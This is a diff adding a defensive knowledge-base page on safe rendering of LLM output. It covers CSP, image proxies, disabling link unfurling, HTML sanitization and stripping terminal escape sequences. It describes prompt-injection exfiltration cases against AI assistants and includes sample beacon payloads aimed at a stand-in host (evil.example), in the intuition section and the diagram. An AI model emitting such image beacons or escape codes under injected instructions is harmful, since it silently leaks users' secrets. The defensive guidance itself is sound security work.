@@ -1,50 +1,56 @@
-<!-- asp:meta id=K21 level=101 status=planned last_reviewed=never template=technique -->
+<!-- asp:meta id=K21 level=101 status=draft last_reviewed=2026-11 template=technique -->
 # Output encoding & safe rendering
 
-> **ASP-K21** · 🟢 101 · Family: output · Maturity: (🧪 research · 🔧 emerging · ✅ production) · Status: 🚧 Planned · Last reviewed: —
-
-<!-- asp:planned-outline:start (delete this block once the page is written) -->
-> [!NOTE]
-> **Planned outline.** This page is a stub. Want to write it? See [CONTRIBUTING.md](../../CONTRIBUTING.md).
->
-> - **Covers:** CSP, image proxies, link-unfurl controls, HTML sanitization
-> - **Diagrams:** render pipeline
-> - **Related:** A05, A06
-<!-- asp:planned-outline:end -->
+> **ASP-K21** · 🟢 101 · Family: output · Maturity: ✅ production · Status: ✍️ Draft · Last reviewed: 2026-11
 
 ## The intuition
 
-<!-- One paragraph a newcomer can follow. -->
+**Rendering raw LLM output straight into a browser DOM, Markdown viewer, or developer terminal lets prompt injection execute XSS, steal secrets via image beacons, or overwrite clipboards silently (`A05`, `A06`).** Even if an agent has **zero** exfiltration tools, an unguarded `![img](https://evil.example/?q=SECRET)` image fetch or `OSC 52` terminal escape code steals context the instant the answer displays on screen (`Lab L03`, `EchoLeak`, `Terminal DiLLMa`). Treat **every model string as untrusted user input at render time (`F13`)**: disable external image loads & link unfurling, apply strict **CSP** and DOM sanitization, and strip terminal ANSI/OSC sequences.
 
 ## The picture
 
 ```mermaid
 flowchart LR
+    classDef untrusted fill:#ffebe9,stroke:#cf222e,color:#82071e
     classDef control fill:#fff8c5,stroke:#9a6700,color:#4d2d00
-    In["Input"] --> T["Technique"]:::control --> Out["Outcome"]
+    classDef trusted fill:#dafbe1,stroke:#1a7f37,color:#116329
+
+    Out["🤖 Raw LLM Reply<br/>![t](https://evil.example/leak?x=SECRET)<br/>&lt;script&gt; · ESC]52 clipboard"]:::untrusted --> Pipe{"🟨 Safe Rendering Gate:<br/>1 · Strip/Proxy External Images & Unfurl (L03)<br/>2 · Strict CSP + Clean HTML Sanitizer<br/>3 · Strip ANSI / OSC Sequences"}:::control
+    Pipe --> Web["🟩 Safe Markdown / Typed JSON Card<br/>(no dynamic external GETs)"]:::trusted
+    Pipe --> CLI["🟩 Plain Clean Terminal Text"]:::trusted
+    linkStyle 1,2 stroke:#1a7f37,stroke-width:2px
 ```
+
+Notice the direct payoff on **`Lab L03`** and **`ForcedLeak` (`B11`)**: turning off dynamic image/anchor rendering closes browser-based exfiltration channels without breaking plain prose answers.
 
 ## How it works
 
-<!-- Mechanism. Pseudo-code where it helps. -->
+1. **Block or neutralize external Markdown images & reference links (`EchoLeak B01`, `Slack AI`, `Lab L03`):** Strip `![]()` images and untrusted URLs inside untrusted sessions (`or rewrite solely to allowlisted static/first-party proxy hosts, checking for reference-style Markdown bypasses [img][ref]`). Enforce `img-src 'none'` or strict static host **Content Security Policy (`F15`)**, pruning expired/abandoned CSP domains (`ForcedLeak`, `B11`).
+2. **Disable automatic link-preview unfurling (`A05`, `CamoLeak`):** Prevent chat apps and webhook renderers from auto-fetching arbitrary links (`GET`) emitted inside assistant outputs. Keep clickable links clearly tagged with origin warnings (`target="_blank" rel="noopener noreferrer"`).
+3. **Render structured schemas & harden HTML/math sanitizers (`GitLab Duo`):** Prefer returning typed JSON fields to native frontend components instead of executing free-form HTML, SVG, or KaTeX math plugins where mismatched parser assumptions bypass DOMPurify (`PI-09 GitLab Duo`, May 2025).
+4. **Strip terminal ANSI / OSC escape sequences (`Terminal DiLLMa`, `Rehberger`, Dec 2024):** Strip control characters (`\x1b`, `\x9b`, OSC 52 clipboard writes, cursor overwrites, title mutations) cleanly from LLM responses and tool logs before writing to developer STDOUT (`A03`, `A06`).
 
 ## What it stops — and what it doesn't
 
 | Stops | Does not stop |
 |---|---|
-|  |  |
+| Silent **Markdown image & link-unfurl exfiltration** (`Lab L03`, `Writer.com`, `Slack AI`, `EchoLeak`), stale-domain CSP leaks (`ForcedLeak`), KaTeX/HTML injection (`GitLab Duo`), and terminal clipboard hijacks (`Terminal DiLLMa`) | Intentional clickable links a human user explicitly clicks anyway (`social engineering` -> pair with domain allowlists `K18` + user warnings `D06`) |
+| Unintended XSS & UI spoofing inside chat widgets (`F14`, `F15`) | Exfiltration sent via **server-side tool calls** like `send_email` / `run_webhook` (`require D04 / K13 / K18`) |
 
 ## Costs & trade-offs
 
-<!-- Latency, utility loss, false positives, engineering effort. -->
+- **Rich UI features vs zero-click leaks:** Teams wanting live external charts, remote badges, or rich previews must route approved static media through authenticated/signed image proxies (`and scrub query-string secrets`) rather than allowing arbitrary model-generated `https://` URLs.
+- **Parser consistency:** Ensure sanitizer and browser renderer use identical Markdown/HTML dialects (`CommonMark` pure text vs raw HTML passthrough disabled) to avoid mXSS / DOMPurify bypass gaps (`GitLab Duo`).
 
 ## Where it comes from
 
-<!-- Paper(s) and reference implementations. Several, not one. Verified citations only. -->
+- **Classic origins:** OWASP XSS Prevention & Content Security Policy (`F13`, `F15`).
+- **AI disclosures:** PromptArmor (*Slack AI*, *Writer.com*), Embrace The Red (*Terminal DiLLMa*, Dec 6, 2024; *Bard*; *ChatGPT*), Legit Security (*GitLab Duo*, May 2025; *CamoLeak*, Sep 2025), and `ForcedLeak` (`Noma Security`, Sep 2025).
 
 ## Related techniques
 
-<!-- Links to other K pages and D pattern pages. -->
+- [A05 · Data exfiltration channels](../../04-attack-classes/A05-exfiltration-channels/README.md) · [A06 · Improper output handling](../../04-attack-classes/A06-improper-output-handling/README.md) · [F15 · Web platform security](../../01-security-fundamentals/F15-web-platform-security.md)
+- [K18 · Egress control](K18-egress-control.md) · **Break-and-Fix lab:** [L03 · Markdown image exfil](../../labs/L03-markdown-image-exfil/README.md)
 
 ---
 [⬅ Back to Part 7B](README.md) · [🏠 Home](../../README.md)
